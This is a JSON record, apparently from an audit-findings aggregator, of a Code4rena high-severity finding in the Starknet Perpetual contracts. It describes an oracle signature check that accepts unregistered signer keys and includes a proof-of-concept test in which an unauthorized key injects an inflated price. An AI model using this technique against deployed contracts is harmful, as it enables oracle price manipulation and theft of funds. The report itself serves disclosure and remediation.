@@ -1,0 +1,99 @@
+{
+  "error": "Categorization LLM call failed: litellm.Timeout: Timeout Error: DeepseekException - litellm.Timeout: Connection timed out after 600.0 seconds.",
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n\n<https://github.com/code-423n4/2025-03-starknet/blob/512889bd5956243c00fc3291a69c3479008a1c8a/workspace/apps/perpetuals/contracts/src/core/components/assets/assets.cairo# L109-L145>\n\n<https://github.com/code-423n4/2025-03-starknet/blob/512889bd5956243c00fc3291a69c3479008a1c8a/workspace/apps/perpetuals/contracts/src/core/components/assets/assets.cairo# L350>\n\n<https://github.com/code-423n4/2025-03-starknet/blob/512889bd5956243c00fc3291a69c3479008a1c8a/workspace/apps/perpetuals/contracts/src/core/components/assets/assets.cairo# L708>\n\n<https://github.com/code-423n4/2025-03-starknet/blob/512889bd5956243c00fc3291a69c3479008a1c8a/workspace/apps/perpetuals/contracts/src/core/components/assets/assets.cairo# L746-L762>\n\n### Finding description and impact\n\nAn oracle is added for a synthetic asset through the governance protected function `assets.add_oracle_to_asset()`. The oracle is saved for a particular asset in the `asset_oracle` storage by mapping its public key to the asset name + oracle name.\n```\n\nfn add_oracle_to_asset(\n    ref self: ComponentState<TContractState>,\n    asset_id: AssetId,\n    oracle_public_key: PublicKey,\n    oracle_name: felt252,\n    asset_name: felt252,\n) {\n    // ...\n    // Validate the oracle does not exist.\n    let asset_oracle_entry = self.asset_oracle.entry(asset_id).entry(oracle_public_key);\n    let asset_oracle_data = asset_oracle_entry.read();\n    assert(asset_oracle_data.is_zero(), ORACLE_ALREADY_EXISTS);\n    // ...\n    // Add the oracle to the asset.\n    let shifted_asset_name = TWO_POW_40.into() * asset_name;\n    asset_oracle_entry.write(shifted_asset_name + oracle_name);\n    // ...\n}\n```\n\nThe function `assets.price_tick()` updates the price of an asset where a list of `signed_prices` is supplied that must only contain prices that were signed by oracles that were added through `assets.\n\n`add_oracle_to_asset()` for that asset. The validation of the list is done in `assets._validate_price_tick()` where `assets._validate_oracle_signature()` is called for each signed price. This function attempts to read from storage the packed asset and oracle names stored against the supplied `signed_price.signer_public_key`, hash the read value with the supplied oracle price and timestamp and validate if the signature supplied for that hash value corresponds to the supplied public key.\n\nHowever, there is no validation if the supplied `signed_price.signer_public_key` is an existing key in storage. For an arbitrary signer key, the `self.asset_oracle.entry(asset_id).read(signed_price.signer_public_key)` operation returns an empty `packed_asset_oracle` instead of a panic halting execution. This allows for an arbitrary `signed_price.signer_public_key` to create a signature over packed asset and oracle names that are 0 and bypass `validate_oracle_siganture()`, therefore, supplying an arbitrary price without the signer key being approved and added by the governance admin through `add_oracle_to_asset()`.\n```\n\nfn _validate_oracle_signature(\n    self: @ComponentState<TContractState>, asset_id: AssetId, signed_price: SignedPrice,\n) {\n    // @audit won't panic on non existing signer_price.signer_public_key\n    let packed_asset_oracle = self\n        .asset_oracle\n        .entry(asset_id)\n        .read(signed_price.signer_public_key);\n    let packed_price_timestamp: felt252 = signed_price.oracle_price.into()\n        * TWO_POW_32.into()\n        + signed_price.timestamp.into();\n    let msg_hash = core::pedersen::pedersen(packed_asset_oracle, packed_price_timestamp);\n    validate_stark_signature(\n        public_key: signed_price.signer_public_key,\n        :msg_hash,\n        signature: signed_price.signature,\n    );\n}\n```\n\n### Recommended mitigation steps\n\nPanic if the supplied `signed_price.signer_public_key` maps to an empty packed oracle name + asset name.\n\n### Proof of Concept\n\n* Place the modified `test_price_tick_basic()` in `test_core.cairo`\n* Execute with `scarb test test_price_tick_basic`\n* The test shows how an invalid oracle can provide signature for `price_tick()`\n```\n\n fn test_price_tick_basic() {\n     let cfg: PerpetualsInitConfig = Default::default();\n     let token_state = cfg.collateral_cfg.token_cfg.deploy();\n     let mut state = setup_state_with_pending_asset(cfg: @cfg, token_state: @token_state);\n     let mut spy = snforge_std::spy_events();\n     let asset_name = 'ASSET_NAME';\n     let oracle1_name = 'ORCL1';\n     let oracle1 = Oracle { oracle_name: oracle1_name, asset_name, key_pair: KEY_PAIR_1() };\n     let synthetic_id = cfg.synthetic_cfg.synthetic_id;\n     cheat_caller_address_once(contract_address: test_address(), caller_address: cfg.app_governor);\n     state\n         .add_oracle_to_asset(\n             asset_id: synthetic_id,\n             oracle_public_key: oracle1.key_pair.public_key,\n             oracle_name: oracle1_name,\n             :asset_name,\n         );\n     let old_time: u64 = Time::now().into();\n     let new_time = Time::now().add(delta: MAX_ORACLE_PRICE_VALIDITY);\n     assert!(state.assets.get_num_of_active_synthetic_assets() == 0);\n     start_cheat_block_timestamp_global(block_timestamp: new_time.into());\n     cheat_caller_address_once(contract_address: test_address(), caller_address: cfg.operator);\n-    let oracle_price: u128 = ORACLE_PRICE;\n+    // @audit can set whatever price here\n+    let oracle_price: u128 = ORACLE_PRICE*1000;\n     let operator_nonce = state.get_operator_nonce();\n+\n+    // @audit use key pair 3 even though the public key hasn't been added through add_oracle_to_asset()\n+    let malicious_oracle_signer = Oracle {oracle_name: '', asset_name: '', key_pair: KEY_PAIR_3()};\n+\n     state\n         .price_tick(\n             :operator_nonce,\n             asset_id: synthetic_id,\n             :oracle_price,\n+            // @audit invalid oracle\n             signed_prices: [\n-                oracle1.get_signed_price(:oracle_price, timestamp: old_time.try_into().unwrap())\n+                malicious_oracle_signer.get_signed_price(:oracle_price, timestamp: old_time.try_into().unwrap())\n             ]\n                 .span(),\n         );\n\n     // Catch the event.\n     let events = spy.get_events().emitted_by(test_address()).events;\n     assert_add_oracle_event_with_expected(\n         spied_event: events[0],\n         asset_id: synthetic_id,\n         :asset_name,\n         oracle_public_key: oracle1.key_pair.public_key,\n         oracle_name: oracle1_name,\n     );\n     assert_asset_activated_event_with_expected(spied_event: events[1], asset_id: synthetic_id);\n     assert_price_tick_event_with_expected(\n-        spied_event: events[2], asset_id: synthetic_id, price: PriceTrait::new(value: 100),\n+        spied_event: events[2], asset_id: synthetic_id, price: PriceTrait::new(value: 100_000),\n     );\n\n     assert!(state.assets.get_synthetic_config(synthetic_id).status == AssetStatus::ACTIVE);\n     assert!(state.assets.get_num_of_active_synthetic_assets() == 1);\n\n     let data = state.assets.get_synthetic_timely_data(synthetic_id);\n     assert!(data.last_price_update == new_time);\n-    assert!(data.price.value() == 100 * PRICE_SCALE);\n+    assert!(data.price.value() == 100_000 * PRICE_SCALE);\n }\n```\n\n**[oded (Starknet Perpetual) confirmed](https://code4rena.com/audits/2025-03-starknet-perpetual/submissions/F-31?commentParent=WQLjyuZFse5)**\n\n---\n\n",
+    "contest_id": "497",
+    "contest_link": "https://code4rena.com/reports/2025-03-starknet-perpetual",
+    "contest_prize_txt": "150000",
+    "finders_count": 11,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 0,
+    "github_link": "https://code4rena.com/audits/2025-03-starknet-perpetual/submissions/F-31",
+    "id": "57694",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "said"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "stonejiajia"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "VulnSeekers"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "oakcobalt"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "krikolkk"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Olugbenga"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "trachev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "b0g0"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xAlix2"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hakunamatata"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "alexxander"
+        }
+      }
+    ],
+    "issues_issuetagscore": [],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "2537",
+    "protocol_name": "Starknet Perpetual",
+    "protocols_protocol": {
+      "name": "Starknet Perpetual",
+      "protocols_protocolcategoryscore": []
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-01-a-malicious-signed-price-can-be-injected-in-assetsprice_tick-code4rena-starknet-perpetual-starknet-perpetual-git",
+    "source_link": "https://code4rena.com/reports/2025-03-starknet-perpetual",
+    "sponsor_link": "",
+    "sponsor_name": "Starknet Perpetual",
+    "summary": "\nThis bug report is about an issue with the way an oracle is added for a synthetic asset in the code for a project called Starknet. The code has a function called `assets.add_oracle_to_asset()` which is used to add an oracle for a specific asset. However, there is a problem with the way this function is validating the list of signed prices that are supplied. This can allow for an arbitrary signer key to create a signature over packed asset and oracle names that are 0 and bypass the validation process. This means that someone could supply an arbitrary price without having the proper approval to do so. The recommended solution is to add a step to validate the signer key before allowing the signature to be used. A proof of concept has been provided to demonstrate this issue.",
+    "title": "[H-01] A malicious signed price can be injected in `assets.price_tick()`"
+  },
+  "generated_at": "2026-02-27T07:03:52.982528+00:00"
+}
